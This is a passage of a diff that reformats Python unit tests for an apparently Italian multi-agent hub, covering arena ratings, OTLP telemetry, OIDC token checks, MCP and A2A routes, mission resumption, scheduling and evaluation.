-                                               [uno["id"], due["id"]])
+        comparison = self.store.add_comparison("come si fa?", [uno["id"], due["id"]])
         self.store.decide_comparison(comparison["id"], due["id"])
         rows = {r["name"]: r for r in self.store.ratings()}
         self.assertGreater(rows["Due"]["rating"], rows["Uno"]["rating"])
@@ -4835,8 +5395,7 @@ class TestArena(unittest.TestCase):
         uno = self._agent("Uno")
         due = self._agent("Due")
         tre = self._agent("Tre")
-        comparison = self.store.add_comparison("x",
-                                               [uno["id"], due["id"], tre["id"]])
+        comparison = self.store.add_comparison("x", [uno["id"], due["id"], tre["id"]])
         self.store.decide_comparison(comparison["id"], tre["id"])
         rows = {r["name"]: r for r in self.store.ratings()}
         self.assertEqual(rows["Tre"]["wins"], 2)
@@ -4849,9 +5408,11 @@ class TestArena(unittest.TestCase):
         b = self._agent("B")
         c = self._agent("C")
         self.store.decide_comparison(
-            self.store.add_comparison("x", [a["id"], b["id"]])["id"], a["id"])
+            self.store.add_comparison("x", [a["id"], b["id"]])["id"], a["id"]
+        )
         self.store.decide_comparison(
-            self.store.add_comparison("x", [a["id"], c["id"]])["id"], a["id"])
+            self.store.add_comparison("x", [a["id"], c["id"]])["id"], a["id"]
+        )
         ratings = [r["rating"] for r in self.store.ratings()]
         self.assertEqual(ratings, sorted(ratings, reverse=True))
 
@@ -4877,7 +5438,8 @@ class TestArena(unittest.TestCase):
         a = self.store.add_agent(name="A", kind="api", provider="p", model="ma")
         b = self.store.add_agent(name="B", kind="api", provider="p", model="mb")
         self.store.decide_comparison(
-            self.store.add_comparison("x", [a["id"], b["id"]])["id"], a["id"])
+            self.store.add_comparison("x", [a["id"], b["id"]])["id"], a["id"]
+        )
         ratings = [r["rating"] for r in self.store.ratings("model")]
         self.assertEqual(ratings, sorted(ratings, reverse=True))
 
@@ -4893,10 +5455,8 @@ class TestArenaHttp(ServerCase):
     """La rotta dell'arena accetta anche la classifica per modello."""
 
     def test_the_arena_route_accepts_model_kind(self):
-        self.server_module.STORE.add_agent(name="Uno", kind="api", provider="p",
-                                           model="m1")
-        self.server_module.STORE.add_agent(name="Due", kind="api", provider="q",
-                                           model="m2")
+        self.server_module.STORE.add_agent(name="Uno", kind="api", provider="p", model="m1")
+        self.server_module.STORE.add_agent(name="Due", kind="api", provider="q", model="m2")
         status, body = self.call("GET", "/api/arena?kind=model")
         self.assertEqual(status, 200)
         self.assertEqual(body.get("kind"), "model")
@@ -4911,51 +5471,71 @@ class TestTelemetry(unittest.TestCase):
         self.store = _temp_store()
 
     def test_a_model_span_maps_to_gen_ai_attributes(self):
-        self.store.add_span(trace_id="a1b2c3d4e5f6", span_id="a1b2c3d4e5f6",
-                            kind="traccia", name="Dora",
-                            agent={"id": "x", "name": "Dora"})
-        self.store.add_span(trace_id="a1b2c3d4e5f6", parent_id="a1b2c3d4e5f6",
-                            kind="modello", name="Dora", model="claude-sonnet-5",
-                            tokens_in=10, tokens_out=5, cost_usd=0.01, ms=200)
+        self.store.add_span(
+            trace_id="a1b2c3d4e5f6",
+            span_id="a1b2c3d4e5f6",
+            kind="traccia",
+            name="Dora",
+            agent={"id": "x", "name": "Dora"},
+        )
+        self.store.add_span(
+            trace_id="a1b2c3d4e5f6",
+            parent_id="a1b2c3d4e5f6",
+            kind="modello",
+            name="Dora",
+            model="claude-sonnet-5",
+            tokens_in=10,
+            tokens_out=5,
+            cost_usd=0.01,
+            ms=200,
+        )
         payload = telemetry.build_otlp(self.store)
         spans = payload["resourceSpans"][0]["scopeSpans"][0]["spans"]
         self.assertEqual(len(spans), 2)
         attrs = {a["key"]: a["value"] for a in spans[1]["attributes"]}
         self.assertEqual(attrs["gen_ai.operation.name"]["stringValue"], "chat")
-        self.assertEqual(attrs["gen_ai.request.model"]["stringValue"],
-                         "claude-sonnet-5")
+        self.assertEqual(attrs["gen_ai.request.model"]["stringValue"], "claude-sonnet-5")
         self.assertEqual(attrs["gen_ai.usage.input_tokens"]["intValue"], "10")
         self.assertEqual(attrs["gen_ai.usage.output_tokens"]["intValue"], "5")
         self.assertEqual(attrs["gen_ai.usage.cost"]["doubleValue"], 0.01)
         self.assertEqual(spans[1]["status"]["code"], 1)
 
     def test_trace_ids_are_padded_to_otlp_lengths(self):
-        span = {"id": "abc123", "traceId": "abc123", "parentId": "", "at": 1000.0,
-                "ms": 0, "kind": "modello", "name": "", "model": "",
-                "tokensIn": 0, "tokensOut": 0, "costUsd": 0, "error": ""}
+        span = {
+            "id": "abc123",
+            "traceId": "abc123",
+            "parentId": "",
+            "at": 1000.0,
+            "ms": 0,
+            "kind": "modello",
+            "name": "",
+            "model": "",
+            "tokensIn": 0,
+            "tokensOut": 0,
+            "costUsd": 0,
+            "error": "",
+        }
         out = telemetry.span_to_otlp(span)
         self.assertEqual(len(out["traceId"]), 32)
         self.assertEqual(len(out["spanId"]), 16)
         self.assertNotIn("parentSpanId", out)
 
     def test_an_error_becomes_an_error_status(self):
-        span = self.store.add_span(trace_id="t", span_id="t", kind="modello",
-                                   name="Dora", error="chiave rifiutata")
+        span = self.store.add_span(
+            trace_id="t", span_id="t", kind="modello", name="Dora", error="chiave rifiutata"
+        )
         out = telemetry.span_to_otlp(span)
         self.assertEqual(out["status"]["code"], 2)
         attrs = {a["key"]: a["value"] for a in out["attributes"]}
-        self.assertEqual(attrs["gen_ai.response.error"]["stringValue"],
-                         "chiave rifiutata")
+        self.assertEqual(attrs["gen_ai.response.error"]["stringValue"], "chiave rifiutata")
 
     def test_export_posts_to_the_collector(self):
         self.store.add_span(trace_id="t", span_id="t", kind="traccia", name="Dora")
         with mock.patch("agenthub.telemetry.httpx.post") as post:
-            post.return_value = mock.Mock(status_code=200,
-                                          raise_for_status=lambda: None)
+            post.return_value = mock.Mock(status_code=200, raise_for_status=lambda: None)
             result = telemetry.export(self.store, "http://localhost:4318", 10)
         self.assertEqual(result["sent"], 1)
-        self.assertEqual(post.call_args.args[0],
-                         "http://localhost:4318/v1/traces")
+        self.assertEqual(post.call_args.args[0], "http://localhost:4318/v1/traces")
 
 
 # ------------------------------------------------------------- SSO (OIDC)
@@ -4965,6 +5545,7 @@ class TestSso(unittest.TestCase):
     def _token(self, claims, secret="segretissimo"):
         def b64(d):
             return base64.urlsafe_b64encode(d).rstrip(b"=").decode()
+
         header = b64(json.dumps({"alg": "HS256"}).encode())
         payload = b64(json.dumps(claims).encode())
         signing = (header + "." + payload).encode()
@@ -4972,36 +5553,56 @@ class TestSso(unittest.TestCase):
         return header + "." + payload + "." + sig
 
     def test_verify_accepts_a_valid_token(self):
-        tok = self._token({"iss": "https://iss", "aud": "client1", "sub": "123",
-                           "nonce": "n", "exp": time.time() + 60})
-        self.assertEqual(sso.verify_id_token(tok, "client1", "https://iss", "n",
-                                             secret="segretissimo")["sub"], "123")
+        tok = self._token(
+            {
+                "iss": "https://iss",
+                "aud": "client1",
+                "sub": "123",
+                "nonce": "n",
+                "exp": time.time() + 60,
+            }
+        )
+        self.assertEqual(
+            sso.verify_id_token(tok, "client1", "https://iss", "n", secret="segretissimo")["sub"],
+            "123",
+        )
 
     def test_verify_rejects_a_wrong_nonce(self):
-        tok = self._token({"iss": "https://iss", "aud": "client1", "sub": "123",
-                           "nonce": "n", "exp": time.time() + 60})
+        tok = self._token(
+            {
+                "iss": "https://iss",
+                "aud": "client1",
+                "sub": "123",
+                "nonce": "n",
+                "exp": time.time() + 60,
+            }
+        )
         with self.assertRaises(ValueError):
-            sso.verify_id_token(tok, "client1", "https://iss", "altra",
-                                secret="segretissimo")
+            sso.verify_id_token(tok, "client1", "https://iss", "altra", secret="segretissimo")
 
     def test_verify_rejects_an_expired_token(self):
-        tok = self._token({"iss": "https://iss", "aud": "client1", "sub": "123",
-                           "exp": time.time() - 10})
+        tok = self._token(
+            {"iss": "https://iss", "aud": "client1", "sub": "123", "exp": time.time() - 10}
+        )
         with self.assertRaises(ValueError):
-            sso.verify_id_token(tok, "client1", "https://iss",
-                                secret="segretissimo")
+            sso.verify_id_token(tok, "client1", "https://iss", secret="segretissimo")
 
     def test_username_prefers_preferred_username_then_email_then_sub(self):
-        self.assertEqual(sso.username_from_claims(
-            {"preferred_username": "a", "email": "b", "sub": "c"}), "a")
+        self.assertEqual(
+            sso.username_from_claims({"preferred_username": "a", "email": "b", "sub": "c"}), "a"
+        )
         self.assertEqual(sso.username_from_claims({"email": "b", "sub": "c"}), "b")
         self.assertEqual(sso.username_from_claims({"sub": "c"}), "c")
         self.assertEqual(sso.username_from_claims({}), "")
 
     def test_authorization_url_carries_the_right_parameters(self):
         url = sso.authorization_url(
-            {"authorization_endpoint": "https://iss/auth"}, "client1",
-            "http://localhost:8801/api/sso/callback", "stato", "nonce")
+            {"authorization_endpoint": "https://iss/auth"},
+            "client1",
+            "http://localhost:8801/api/sso/callback",
+            "stato",
+            "nonce",
+        )
         self.assertIn("response_type=code", url)
         self.assertIn("client_id=client1", url)
         self.assertIn("state=stato", url)
@@ -5029,34 +5630,51 @@ class TestSsoHttp(ServerCase):
         def make_token(claims):
             header = b64(json.dumps({"alg": "HS256"}).encode())
             payload = b64(json.dumps(claims).encode())
-            sig = b64(hmac.new(secret.encode(), (header + "." + payload).encode(),
-                               hashlib.sha256).digest())
+            sig = b64(
+                hmac.new(
+                    secret.encode(), (header + "." + payload).encode(), hashlib.sha256
+                ).digest()
+            )
             return header + "." + payload + "." + sig
 
-        config = {"authorization_endpoint": "https://iss/auth",
-                  "token_endpoint": "https://iss/token"}
+        config = {
+            "authorization_endpoint": "https://iss/auth",
+            "token_endpoint": "https://iss/token",
+        }
         sm = self.server_module
         nonce_holder = {}
 
         def fake_exchange(*_args, **_kwargs):
-            claims = {"iss": "https://iss", "aud": "client1", "sub": "u1",
-                      "email": "sso@example.com", "nonce": nonce_holder["nonce"],
-                      "exp": time.time() + 60}
+            claims = {
+                "iss": "https://iss",
+                "aud": "client1",
+                "sub": "u1",
+                "email": "sso@example.com",
+                "nonce": nonce_holder["nonce"],
+                "exp": time.time() + 60,
+            }
             return {"id_token": make_token(claims)}
 
-        with mock.patch.object(sm.sso, "configured",
-                               return_value={"issuer": "https://iss",
-                                             "clientId": "client1",
-                                             "clientSecret": secret}), \
-             mock.patch.object(sm.sso, "discover", return_value=config), \
-             mock.patch.object(sm.sso, "exchange", side_effect=fake_exchange):
+        with (
+            mock.patch.object(
+                sm.sso,
+                "configured",
+                return_value={
+                    "issuer": "https://iss",
+                    "clientId": "client1",
+                    "clientSecret": secret,
+                },
+            ),
+            mock.patch.object(sm.sso, "discover", return_value=config),
+            mock.patch.object(sm.sso, "exchange", side_effect=fake_exchange),
+        ):
             status, authz = self.call("GET", "/api/sso/authorize", token=False)
             self.assertEqual(status, 200)
             state = authz["state"]
             nonce_holder["nonce"] = sm.SSO_STATES[state]["nonce"]
             status, body = self.call(
-                "GET", f"/api/sso/callback?code=xx&state={state}&json=1",
-                token=False)
+                "GET", f"/api/sso/callback?code=xx&state={state}&json=1", token=False
+            )
             self.assertEqual(status, 200)
             self.assertTrue(body.get("token"))
             self.assertEqual(body["user"]["username"], "sso@example.com")
@@ -5086,8 +5704,10 @@ class TestParsers(unittest.TestCase):
             self.assertIsInstance(caps[key], bool)
 
     def test_strip_html_leaves_the_readable_text(self):
-        html = "<html><head><style>a{color:red}</style></head><body>" \
-               "<h1>Titolo</h1><p>Ciao &amp; arrivederci</p></body></html>"
+        html = (
+            "<html><head><style>a{color:red}</style></head><body>"
+            "<h1>Titolo</h1><p>Ciao &amp; arrivederci</p></body></html>"
+        )
         text = parsers.strip_html(html)
         self.assertIn("Titolo", text)
         self.assertIn("Ciao & arrivederci", text)
@@ -5101,14 +5721,14 @@ class TestKnowledgeImportHttp(ServerCase):
     def test_importing_a_text_file_creates_a_document(self):
         path = Path(tempfile.mkdtemp()) / "verbale.txt"
         path.write_text("il server ascolta sulla porta 8801", encoding="utf-8")
-        status, body = self.call("POST", "/api/knowledge/import",
-                                 {"path": str(path)})
+        status, body = self.call("POST", "/api/knowledge/import", {"path": str(path)})
         self.assertEqual(status, 200)
         self.assertGreater(body["document"]["chunks"], 0)
 
     def test_importing_a_missing_file_is_a_404(self):
-        status, body = self.call("POST", "/api/knowledge/import",
-                                 {"path": "/non/esiste/da/nessuna/parte.txt"})
+        status, body = self.call(
+            "POST", "/api/knowledge/import", {"path": "/non/esiste/da/nessuna/parte.txt"}
+        )
         self.assertEqual(status, 404)
 
 
@@ -5116,10 +5736,12 @@ class TestKnowledgeIngestHttp(ServerCase):
     """L'ingest da URL, da un browser vero (rete simulata)."""
 
     def test_ingesting_a_url_creates_a_document(self):
-        with mock.patch("agenthub.parsers.fetch_text",
-                        return_value="la guida parla della porta 8801"):
-            status, body = self.call("POST", "/api/knowledge/ingest",
-                                     {"url": "https://esempio.it/guida"})
+        with mock.patch(
+            "agenthub.parsers.fetch_text", return_value="la guida parla della porta 8801"
+        ):
+            status, body = self.call(
+                "POST", "/api/knowledge/ingest", {"url": "https://esempio.it/guida"}
+            )
         self.assertEqual(status, 200)
         self.assertEqual(len(body["documents"]), 1)
         self.assertEqual(body["documents"][0]["url"], "https://esempio.it/guida")
@@ -5127,9 +5749,11 @@ class TestKnowledgeIngestHttp(ServerCase):
     def test_a_broken_url_is_reported_not_fatal(self):
         def fail(_url):
             raise RuntimeError("non raggiungibile")
+
         with mock.patch("agenthub.parsers.fetch_text", side_effect=fail):
-            status, body = self.call("POST", "/api/knowledge/ingest",
-                                     {"url": "https://esempio.it/rotto"})
+            status, body = self.call(
+                "POST", "/api/knowledge/ingest", {"url": "https://esempio.it/rotto"}
+            )
         self.assertEqual(status, 200)
         self.assertEqual(len(body["documents"]), 0)
         self.assertEqual(len(body["errors"]), 1)
@@ -5144,15 +5768,16 @@ class TestA2a(unittest.TestCase):
     """Le funzioni pure di Agent2Agent, senza rete."""
 
     def test_a_card_describes_the_agent(self):
-        card = a2a.agent_card({"name": "Dora", "role": "rivede il codice",
-                               "capabilities": ["shell"]}, "http://localhost:8801")
+        card = a2a.agent_card(
+            {"name": "Dora", "role": "rivede il codice", "capabilities": ["shell"]},
+            "http://localhost:8801",
+        )
         self.assertEqual(card["name"], "Dora")
         self.assertTrue(card["url"].endswith("/api/a2a/rpc"))
         self.assertEqual(card["skills"][0]["id"], "shell")
 
     def test_text_of_message_joins_parts(self):
-        msg = {"parts": [{"kind": "text", "text": "ciao"},
-                         {"kind": "text", "text": "mondo"}]}
+        msg = {"parts": [{"kind": "text", "text": "ciao"}, {"kind": "text", "text": "mondo"}]}
         self.assertEqual(a2a.text_of_message(msg), "ciao\nmondo")
 
     def test_text_from_result_unpacks_the_message(self):
@@ -5163,7 +5788,8 @@ class TestA2a(unittest.TestCase):
         with mock.patch("agenthub.a2a.httpx.post") as post:
             post.return_value = mock.Mock(
                 raise_for_status=lambda: None,
-                json=lambda: {"result": {"message": {"parts": [{"text": "ok"}]}}})
+                json=lambda: {"result": {"message": {"parts": [{"text": "ok"}]}}},
+            )
             out = a2a.send_message({"url": "http://peer/api/a2a/rpc"}, "salve")
         self.assertEqual(out, "ok")
         payload = post.call_args.kwargs["json"]
@@ -5175,40 +5801,52 @@ class TestA2aHttp(ServerCase):
     """Le rotte A2A viste da un browser vero."""
 
     def test_cards_list_the_local_agents(self):
-        self.server_module.STORE.add_agent(name="Dora", kind="api", provider="p",
-                                           model="m")
+        self.server_module.STORE.add_agent(name="Dora", kind="api", provider="p", model="m")
         status, body = self.call("GET", "/api/a2a/cards")
         self.assertEqual(status, 200)
         self.assertTrue(any(c["name"] == "Dora" for c in body["agents"]))
 
     def test_rpc_routes_a_message_to_an_agent(self):
-        agent = self.server_module.STORE.add_agent(name="Dora", kind="api",
-                                                   provider="p", model="m")
+        agent = self.server_module.STORE.add_agent(name="Dora", kind="api", provider="p", model="m")
         sm = self.server_module
-        with mock.patch.object(sm.HUB, "say_to_agent_now",
-                               return_value={"text": "ciao da Dora",
-                                             "agentName": "Dora"}):
-            status, body = self.call("POST", "/api/a2a/rpc", {
-                "jsonrpc": "2.0", "id": 1, "method": "message/send",
-                "params": {"agentId": agent["id"],
-                           "message": {"role": "user",
-                                       "parts": [{"kind": "text",
-                                                  "text": "salve"}]}}})
+        with mock.patch.object(
+            sm.HUB, "say_to_agent_now", return_value={"text": "ciao da Dora", "agentName": "Dora"}
+        ):
+            status, body = self.call(
+                "POST",
+                "/api/a2a/rpc",
+                {
+                    "jsonrpc": "2.0",
+                    "id": 1,
+                    "method": "message/send",
+                    "params": {
+                        "agentId": agent["id"],
+                        "message": {"role": "user", "parts": [{"kind": "text", "text": "salve"}]},
+                    },
+                },
+            )
         self.assertEqual(status, 200)
-        self.assertEqual(body["result"]["message"]["parts"][0]["text"],
-                         "ciao da Dora")
+        self.assertEqual(body["result"]["message"]["parts"][0]["text"], "ciao da Dora")
 
 
 # -------------------------------------------------------- MCP (server)
+
 
 class TestMcp(unittest.TestCase):
     """Le funzioni pure del server MCP, senza rete ne' database."""
 
     def test_tools_list_names_the_five_tools(self):
         names = [t["name"] for t in mcp_server.tools_list()]
-        self.assertEqual(names, ["elenca_agenti", "elenca_stanze",
-                                 "invia_a_agente", "scrivi_in_stanza",
-                                 "cerca_conversazioni"])
+        self.assertEqual(
+            names,
+            [
+                "elenca_agenti",
+                "elenca_stanze",
+                "invia_a_agente",
+                "scrivi_in_stanza",
+                "cerca_conversazioni",
+            ],
+        )
 
     def test_discover_and_initialize_present_the_server(self):
         result = mcp_server.dispatch(None, None, "server/discover")
@@ -5231,9 +5869,17 @@ class TestMcp(unittest.TestCase):
 
     def test_elenca_agenti_describes_them(self):
         store = mock.Mock()
-        store.agents.return_value = [{"id": "a", "name": "Dora", "kind": "api",
-                                      "model": "m", "role": "rivede il codice",
-                                      "capabilities": ["shell"], "enabled": True}]
+        store.agents.return_value = [
+            {
+                "id": "a",
+                "name": "Dora",
+                "kind": "api",
+                "model": "m",
+                "role": "rivede il codice",
+                "capabilities": ["shell"],
+                "enabled": True,
+            }
+        ]
         result = mcp_server.call_tool(store, None, "elenca_agenti", {})
         text = result["content"][0]["text"]
         self.assertIn("Dora", text)
@@ -5245,24 +5891,26 @@ class TestMcp(unittest.TestCase):
         store.agent.return_value = {"id": "a", "name": "Dora"}
         hub = mock.Mock()
         hub.say_to_agent_now.return_value = {"text": "ciao"}
-        result = mcp_server.call_tool(store, hub, "invia_a_agente",
-                                      {"agente": "Dora", "testo": "salve"})
+        result = mcp_server.call_tool(
+            store, hub, "invia_a_agente", {"agente": "Dora", "testo": "salve"}
+        )
         self.assertEqual(result["content"][0]["text"], "ciao")
 
     def test_an_unknown_agent_is_an_error(self):
         store = mock.Mock()
         store.agent.return_value = None
         store.agents.return_value = []
-        result = mcp_server.call_tool(store, None, "invia_a_agente",
-                                      {"agente": "Nessuno", "testo": "x"})
+        result = mcp_server.call_tool(
+            store, None, "invia_a_agente", {"agente": "Nessuno", "testo": "x"}
+        )
         self.assertTrue(result["isError"])
 
     def test_search_returns_snippets(self):
         store = mock.Mock()
-        store.search_messages.return_value = [{"author": "Dora", "thread": "agent:a",
-                                               "snippet": "errore chiave qui"}]
-        result = mcp_server.call_tool(store, None, "cerca_conversazioni",
-                                      {"query": "errore"})
+        store.search_messages.return_value = [
+            {"author": "Dora", "thread": "agent:a", "snippet": "errore chiave qui"}
+        ]
+        result = mcp_server.call_tool(store, None, "cerca_conversazioni", {"query": "errore"})
         self.assertIn("errore chiave qui", result["content"][0]["text"])
 
 
@@ -5277,50 +5925,76 @@ class TestMcpHttp(ServerCase):
         self.assertIn("elenca_agenti", body["tools"])
 
     def test_rpc_lists_the_tools(self):
-        status, body = self.call("POST", "/api/mcp/rpc",
-                                 {"jsonrpc": "2.0", "id": 1, "method": "tools/list",
-                                  "params": {}})
+        status, body = self.call(
+            "POST",
+            "/api/mcp/rpc",
+            {"jsonrpc": "2.0", "id": 1, "method": "tools/list", "params": {}},
+        )
         self.assertEqual(status, 200)
         self.assertEqual(len(body["result"]["tools"]), 5)
 
     def test_rpc_describes_the_agents(self):
-        self.server_module.STORE.add_agent(name="Dora", kind="api", provider="p",
-                                           model="m", role="rivede il codice")
-        status, body = self.call("POST", "/api/mcp/rpc",
-                                 {"jsonrpc": "2.0", "id": 2, "method": "tools/call",
-                                  "params": {"name": "elenca_agenti",
-                                             "arguments": {}}})
+        self.server_module.STORE.add_agent(
+            name="Dora", kind="api", provider="p", model="m", role="rivede il codice"
+        )
+        status, body = self.call(
+            "POST",
+            "/api/mcp/rpc",
+            {
+                "jsonrpc": "2.0",
+                "id": 2,
+                "method": "tools/call",
+                "params": {"name": "elenca_agenti", "arguments": {}},
+            },
+        )
         self.assertEqual(status, 200)
         text = body["result"]["content"][0]["text"]
         self.assertIn("Dora", text)
         self.assertIn("rivede il codice", text)
 
     def test_rpc_routes_to_an_agent(self):
-        agent = self.server_module.STORE.add_agent(name="Dora", kind="api",
-                                                   provider="p", model="m")
-        with mock.patch.object(self.server_module.HUB, "say_to_agent_now",
-                               return_value={"text": "ciao da Dora"}):
-            status, body = self.call("POST", "/api/mcp/rpc",
-                                     {"jsonrpc": "2.0", "id": 3, "method": "tools/call",
-                                      "params": {"name": "invia_a_agente",
-                                                 "arguments": {"agente": agent["id"],
-                                                               "testo": "salve"}}})
+        agent = self.server_module.STORE.add_agent(name="Dora", kind="api", provider="p", model="m")
+        with mock.patch.object(
+            self.server_module.HUB, "say_to_agent_now", return_value={"text": "ciao da Dora"}
+        ):
+            status, body = self.call(
+                "POST",
+                "/api/mcp/rpc",
+                {
+                    "jsonrpc": "2.0",
+                    "id": 3,
+                    "method": "tools/call",
+                    "params": {
+                        "name": "invia_a_agente",
+                        "arguments": {"agente": agent["id"], "testo": "salve"},
+                    },
+                },
+            )
         self.assertEqual(status, 200)
         self.assertEqual(body["result"]["content"][0]["text"], "ciao da Dora")
 
     def test_an_unknown_tool_is_a_json_rpc_error(self):
-        status, body = self.call("POST", "/api/mcp/rpc",
-                                 {"jsonrpc": "2.0", "id": 4, "method": "tools/call",
-                                  "params": {"name": "boh", "arguments": {}}})
+        status, body = self.call(
+            "POST",
+            "/api/mcp/rpc",
+            {
+                "jsonrpc": "2.0",
+                "id": 4,
+                "method": "tools/call",
+                "params": {"name": "boh", "arguments": {}},
+            },
+        )
         self.assertEqual(status, 200)
         self.assertEqual(body["error"]["code"], -32602)
 
     def test_the_server_can_be_switched_off(self):
         self.server_module.STORE.set_setting("mcp_server", False)
         try:
-            status, body = self.call("POST", "/api/mcp/rpc",
-                                     {"jsonrpc": "2.0", "id": 5, "method": "tools/list",
-                                      "params": {}})
+            status, body = self.call(
+                "POST",
+                "/api/mcp/rpc",
+                {"jsonrpc": "2.0", "id": 5, "method": "tools/list", "params": {}},
+            )
         finally:
             self.server_module.STORE.set_setting("mcp_server", True)
         self.assertEqual(status, 200)
@@ -5329,17 +6003,19 @@ class TestMcpHttp(ServerCase):
 
 # ------------------------------------------------- ripresa dopo riavvio
 
+
 class TestMissionResume(HubCase):
     """Una missione interrotta da un riavvio riparte dallo stesso filo."""
 
     def _half_done(self):
-        boss = self.store.add_agent(name="Capo", kind="api", provider="deepseek",
-                                    model="deepseek-chat")
+        boss = self.store.add_agent(
+            name="Capo", kind="api", provider="deepseek", model="deepseek-chat"
+        )
         thread = "mission:" + "a" * 12
-        self.store.add_message(thread, "system", "Missione",
-                               "Missione affidata a Capo: sistemare il tetto")
-        self.store.add_message(thread, "system", "Missione",
-                               "Mossa 1: creato l'agente Muratore")
+        self.store.add_message(
+            thread, "system", "Missione", "Missione affidata a Capo: sistemare il tetto"
+        )
+        self.store.add_message(thread, "system", "Missione", "Mossa 1: creato l'agente Muratore")
         return boss, thread
 
     def test_a_thread_without_its_last_line_is_an_interrupted_mission(self):
@@ -5351,39 +6027,55 @@ class TestMissionResume(HubCase):
 
     def test_a_closed_mission_is_not_offered_again(self):
         _, thread = self._half_done()
-        self.store.add_message(thread, "system", "Missione",
-                               "Missione chiusa: obiettivo raggiunto")
+        self.store.add_message(thread, "system", "Missione", "Missione chiusa: obiettivo raggiunto")
         self.assertEqual(mission_module.interrupted(self.store), [])
 
     def test_resuming_keeps_the_same_thread_and_the_work_already_done(self):
-        self.install(FakeProvider(reply=lambda a, m:
-            "va bene\n\n```hub\n[{\"azione\": \"fine\", \"motivo\": \"fatto\"}]\n```"))
+        self.install(
+            FakeProvider(
+                reply=lambda a, m: 'va bene\n\n```hub\n[{"azione": "fine", "motivo": "fatto"}]\n```'
+            )
+        )
         _, thread = self._half_done()
-        outcome = mission_module.resume(self.store, self.hub, self.events.append,
-                                        "a" * 12)
+        outcome = mission_module.resume(self.store, self.hub, self.events.append, "a" * 12)
         self.assertEqual(outcome.get("thread"), thread)
-        self.assertTrue(_wait_for(lambda: any(
-            "ripresa dopo un'interruzione" in (m["text"] or "")
-            for m in self.store.messages(thread))))
-        self.assertTrue(_wait_for(lambda: any(
-            (m["text"] or "").startswith("Missione chiusa")
-            for m in self.store.messages(thread)), 20))
-        self.assertTrue(any("creato l'agente Muratore" in (m["text"] or "")
-                            for m in self.store.messages(thread)))
+        self.assertTrue(
+            _wait_for(
+                lambda: any(
+                    "ripresa dopo un'interruzione" in (m["text"] or "")
+                    for m in self.store.messages(thread)
+                )
+            )
+        )
+        self.assertTrue(
+            _wait_for(
+                lambda: any(
+                    (m["text"] or "").startswith("Missione chiusa")
+                    for m in self.store.messages(thread)
+                ),
+                20,
+            )
+        )
+        self.assertTrue(
+            any(
+                "creato l'agente Muratore" in (m["text"] or "") for m in self.store.messages(thread)
+            )
+        )
 
     def test_a_mission_whose_boss_is_gone_says_so(self):
         boss, _ = self._half_done()
         self.store.update_agent(boss["id"], enabled=0)
-        outcome = mission_module.resume(self.store, self.hub,
-                                        self.events.append, "a" * 12)
+        outcome = mission_module.resume(self.store, self.hub, self.events.append, "a" * 12)
         self.assertIn("Capo", outcome["error"])
 
     def test_an_unknown_mission_is_refused(self):
-        self.assertIn("error", mission_module.resume(
-            self.store, self.hub, self.events.append, "f" * 12))
+        self.assertIn(
+            "error", mission_module.resume(self.store, self.hub, self.events.append, "f" * 12)
+        )
 
 
 # ------------------------------------------------------ agenti su orario
+
 
 class TestSchedule(unittest.TestCase):
     """Il calcolo dell'ora: la parte che, se sbaglia, sbaglia in silenzio."""
@@ -5401,24 +6093,21 @@ class TestSchedule(unittest.TestCase):
 
     def test_an_interval_is_counted_from_now(self):
         now = 1_000_000.0
-        self.assertEqual(
-            schedule_module.next_run({"everyMin": 30}, now), now + 1800)
+        self.assertEqual(schedule_module.next_run({"everyMin": 30}, now), now + 1800)
 
     def test_a_nonsense_clock_falls_back_to_the_interval(self):
         now = 1_000_000.0
         self.assertEqual(
-            schedule_module.next_run({"atHhmm": "25:99", "everyMin": 10}, now),
-            now + 600)
+            schedule_module.next_run({"atHhmm": "25:99", "everyMin": 10}, now), now + 600
+        )
 
     def test_nothing_set_means_never(self):
         self.assertEqual(schedule_module.next_run({}, 1_000_000.0), 0.0)
 
     def test_it_says_in_words_what_it_will_do(self):
-        self.assertEqual(schedule_module.describe({"atHhmm": "08:05"}),
-                         "ogni giorno alle 08:05")
+        self.assertEqual(schedule_module.describe({"atHhmm": "08:05"}), "ogni giorno alle 08:05")
         self.assertEqual(schedule_module.describe({"everyMin": 120}), "ogni 2 ore")
-        self.assertEqual(schedule_module.describe({"everyMin": 15}),
-                         "ogni 15 minuti")
+        self.assertEqual(schedule_module.describe({"everyMin": 15}), "ogni 15 minuti")
 
 
 class TestScheduleInWork(HubCase):
@@ -5426,8 +6115,7 @@ class TestScheduleInWork(HubCase):
 
     def setUp(self):
         super().setUp()
-        self.scheduler = schedule_module.Scheduler(self.store, self.hub,
-                                                   self.events.append)
+        self.scheduler = schedule_module.Scheduler(self.store, self.hub, self.events.append)
 
     def test_only_what_is_due_starts(self):
         self.install(FakeProvider())
@@ -5480,21 +6168,21 @@ class TestScheduleInWork(HubCase):
 
 # ------------------------------------------------------- prove di valutazione
 
+
 class TestEvaluate(HubCase):
     """Gli stessi compiti, piu' modelli, e i numeri che ne escono."""
 
     def _file(self, righe: list[dict]) -> Path:
         folder = Path(tempfile.mkdtemp())
         path = folder / "valutazione.jsonl"
-        path.write_text("\n".join(json.dumps(r, ensure_ascii=False)
-                                   for r in righe), encoding="utf-8")
+        path.write_text(
+            "\n".join(json.dumps(r, ensure_ascii=False) for r in righe), encoding="utf-8"
+        )
         return path
 
     def test_the_tasks_come_from_the_exported_file(self):
-        path = self._file([{"compito": "primo"}, {"compito": "secondo"},
-                           {"non": "un compito"}])
-        self.assertEqual(evaluate_module.load_tasks(path, 10),
-                         ["primo", "secondo"])
+        path = self._file([{"compito": "primo"}, {"compito": "secondo"}, {"non": "un compito"}])
+        self.assertEqual(evaluate_module.load_tasks(path, 10), ["primo", "secondo"])
 
     def test_a_missing_file_is_not_a_crash(self):
         self.assertEqual(evaluate_module.load_tasks(Path("/non/ci/sono"), 5), [])
@@ -5505,24 +6193,33 @@ class TestEvaluate(HubCase):
 
     def test_without_tasks_nothing_starts(self):
         agent = self.store.add_agent(name="Uno")
-        self.assertIn("error", evaluate_module.start(
-            self.store, self.hub, self.events.append, [], [agent]))
+        self.assertIn(
+            "error", evaluate_module.start(self.store, self.hub, self.events.append, [], [agent])
+        )
 
     def test_without_agents_nothing_starts(self):
-        self.assertIn("error", evaluate_module.start(
-            self.store, self.hub, self.events.append, ["un compito"], []))
+        self.assertIn(
+            "error",
+            evaluate_module.start(self.store, self.hub, self.events.append, ["un compito"], []),
+        )
 
     def test_every_agent_does_every_task_and_the_table_adds_up(self):
         self.install(FakeProvider())
-        uno = self.store.add_agent(name="Uno", kind="api", provider="deepseek",
-                                   model="deepseek-chat")
